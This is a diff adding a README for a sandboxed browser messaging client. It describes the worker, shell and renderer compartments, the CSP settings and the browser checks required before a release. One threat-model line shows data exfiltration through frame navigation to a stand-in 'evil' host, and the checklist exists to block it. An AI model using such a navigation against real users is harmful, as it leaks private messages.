@@ -1,0 +1,28 @@
+# signal-web UI
+
+Three compartments (see `docs/superpowers/specs/2026-11-18-signal-web-design.md`, "ui/"):
+
+- `src/worker.ts`: a dedicated module Worker. It is the only code that loads the wasm core (keys, encrypted store, relay WebSocket).
+- `src/shell.ts` / `src/shell-app.ts`: the top page. It boots the worker and the renderer, routes the validated message set (`src/protocol.ts`) between them, holds the Web Lock and runs the service-worker integrity watcher. It also confirms links. It never renders message content.
+- `src/renderer/`: a sandboxed `srcdoc` iframe (`sandbox="allow-scripts"`, opaque origin) with a hashed CSP that sets `connect-src 'none'`. All untrusted text is rendered via `textContent`.
+
+```
+npm ci && npm run build   # tsc -> build/, then build.mjs (srcdoc + CSP hashes, index-app.html)
+npm test                  # node --test against build/
+../scripts/check-sinks.sh # no HTML sinks in src/
+```
+
+`build/renderer-csp.json` holds the renderer's script and style hashes and the Trusted Types policy name. The srcdoc document inherits the shell's CSP, so the shell's signed headers must allow both hashes and `trusted-types signal-web-srcdoc`.
+
+## Release-blocking browser checks (not covered by the node tests)
+
+The tests run in node with linkedom. Before a release, check the following in current Firefox, Chrome and Safari:
+
+1. **Renderer self-navigation exfiltration (Task 16).** A compromised renderer can still navigate its own frame (`location = "https://evil/?" + data`). CSP has no `navigate-to`, and the sandbox allows a frame to navigate itself. The shell's signed CSP must block this with `frame-src 'none'` (or the tightest value that still loads the `srcdoc` iframe).
+   - Verify that the renderer loads.
+   - Verify that `location.href = "https://example.org/"` run in the renderer's console is blocked and that no request leaves the browser (check the network panel).
+2. The renderer CSP is enforced: inline script and style hashes match, `connect-src 'none'` and `webrtc 'block'` apply, and `require-trusted-types-for 'script'` holds (Chrome).
+3. The shell's Trusted Types policy `signal-web-srcdoc` is allowed by the shell CSP, so the iframe mounts.
+4. Port handover, the module Worker and the wasm load all work under COOP `same-origin` / COEP `require-corp`.
+5. Unlock/Create, Send (button click and Enter) and the link dialog work. The renderer must not use `<form>`, because the sandbox lacks `allow-forms`.
+6. A second tab shows "open in another tab". A tampered `sw.js` update shows the integrity alert and locks the client.
